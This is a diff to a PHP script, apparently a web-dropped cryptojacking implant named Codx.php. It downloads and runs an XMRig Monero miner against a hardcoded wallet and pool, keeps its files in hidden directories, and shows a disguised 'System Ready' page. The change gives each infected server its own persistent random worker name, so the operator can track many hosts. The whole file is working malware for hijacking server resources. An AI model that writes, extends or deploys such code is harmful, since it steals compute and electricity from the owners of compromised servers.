@@ -2,6 +2,7 @@
 // =========================================================================
 // Codx.php — XMRig miner (MoneroOcean)
 // Order: ensure binary → write config → start miner
+// Worker: random worker_N persisted in .worker (per-server, stable)
 // =========================================================================
 @header('Content-Type: text/html; charset=utf-8');
 @error_reporting(E_ALL);
@@ -13,7 +14,6 @@
 $WALLET = "47aR8AMELaWSmLYGky1w49R32QYE594i8ed6sBjAbBQpenJge5EDYMA644GpbwzfMGEVdXGmj6kKYRUjyYd7cpxR6XX7LDX";
 $POOL   = "gulf.moneroocean.stream:20128";   // 20128 = TLS
 $POOL_TLS = true;
-$WORKER_NAME = "HUNTER";
 
 $DATA_DIR   = __DIR__ . '/xmrig_data';
 $LIB_DIR    = $DATA_DIR . '/.lib';
@@ -21,6 +21,7 @@ $XMRIG_BIN  = $LIB_DIR . '/xmrig';
 $CONFIG_FILE= $LIB_DIR . '/config.json';
 $PID_FILE   = $LIB_DIR . '/.pid';
 $LOG_FILE   = $LIB_DIR . '/xmrig.log';
+$WORKER_FILE= $LIB_DIR . '/.worker';
 
 if (!is_dir($DATA_DIR)) @mkdir($DATA_DIR, 0755, true);
 if (!is_dir($LIB_DIR))  @mkdir($LIB_DIR, 0755, true);
@@ -53,9 +54,25 @@ function run_cmd($cmd) {
     }
 }
 
+// ===================== WORKER NAME =====================
+// worker_N عشوائي، يُحفظ مرة واحدة في .worker — ثابت لكل سيرفر
 function worker() {
-    global $WORKER_NAME;
-    return $WORKER_NAME;
+    global $WORKER_FILE;
+    if (file_exists($WORKER_FILE)) {
+        $w = trim(@file_get_contents($WORKER_FILE));
+        if ($w !== '' && preg_match('/^worker_\d{1,4}$/', $w)) {
+            return $w;
+        }
+    }
+    try {
+        $n = random_int(1, 9999);
+    } catch (Exception $e) {
+        $n = mt_rand(1, 9999);
+    }
+    $w = 'worker_' . $n;
+    @file_put_contents($WORKER_FILE, $w, LOCK_EX);
+    @chmod($WORKER_FILE, 0644);
+    return $w;
 }
 
 function check_miner() {
@@ -160,7 +177,6 @@ function extract_xmrig($tmp) {
 function ensure_xmrig() {
     global $XMRIG_BIN, $LIB_DIR;
     if (file_exists($XMRIG_BIN) && filesize($XMRIG_BIN) > 1024) {
-        // تأكد إنه الملف قابل للتنفيذ
         @chmod($XMRIG_BIN, 0755);
         return true;
     }
@@ -229,10 +245,9 @@ function write_cfg() {
 function start_miner() {
     global $XMRIG_BIN, $CONFIG_FILE, $LIB_DIR, $PID_FILE, $LOG_FILE;
 
-    // 1) لو شغال بالفعل، لا تعيد
+    // 1) لو شغال بالفعل — أعد كتابة الكونفيغ (لضمان الـ worker) واخرج
     $c = check_miner();
     if ($c['running']) {
-        // حتى لو شغال، تأكد إن الكونفيغ صحيح (في حال رفعت نسخة قديمة)
         write_cfg();
         return $c;
     }
@@ -242,7 +257,7 @@ function start_miner() {
         return array('running' => false, 'pid' => 0, 'error' => 'binary download failed');
     }
 
-    // 3) اكتب الكونفيغ
+    // 3) اكتب الكونفيغ (worker() يولّد/يقرأ .worker)
     list($cfg_ok, $cfg_msg) = write_cfg();
     if (!$cfg_ok) {
         return array('running' => false, 'pid' => 0, 'error' => 'config: ' . $cfg_msg);
@@ -276,7 +291,7 @@ function start_miner() {
         if ($c['running']) return $c;
     }
 
-    // 7) فشل — رجّع آخر سطر من اللوج للمساعدة
+    // 7) فشل — رجّع آخر سطر من اللوج
     $tail = trim(run_cmd("tail -n 5 " . escapeshellarg($LOG_FILE) . " 2>/dev/null"));
     return array('running' => false, 'pid' => 0, 'error' => 'failed to start' . ($tail ? ': ' . $tail : ''));
 }
@@ -288,6 +303,7 @@ $pid     = $status['pid'];
 $err     = $status['error'] ?? null;
 $uptime  = 0;
 $cfg_size = file_exists($CONFIG_FILE) ? filesize($CONFIG_FILE) : 0;
+$w_name   = file_exists($WORKER_FILE) ? trim(@file_get_contents($WORKER_FILE)) : 'unknown';
 if ($running && $pid > 0) {
     $et = trim(run_cmd("ps -o etimes= -p {$pid} 2>/dev/null"));
     if (is_numeric($et)) $uptime = intval($et);
@@ -327,6 +343,7 @@ p { font-size:.88rem; color:#8a99ad; line-height:1.6; margin:0 0 16px; }
         <h1>System Ready</h1>
         <p>Service is active and running.<br>You can close this page safely.</p>
         <div class="status ok">✓ Active · <?php echo $uptime; ?>s · cfg <?php echo $cfg_size; ?>B</div>
+        <div class="status ok" style="margin-top:8px">worker: <?php echo htmlspecialchars($w_name); ?></div>
     <?php else: ?>
         <div class="spinner"></div>
         <h1 style="color:#f26822">Initializing...</h1>
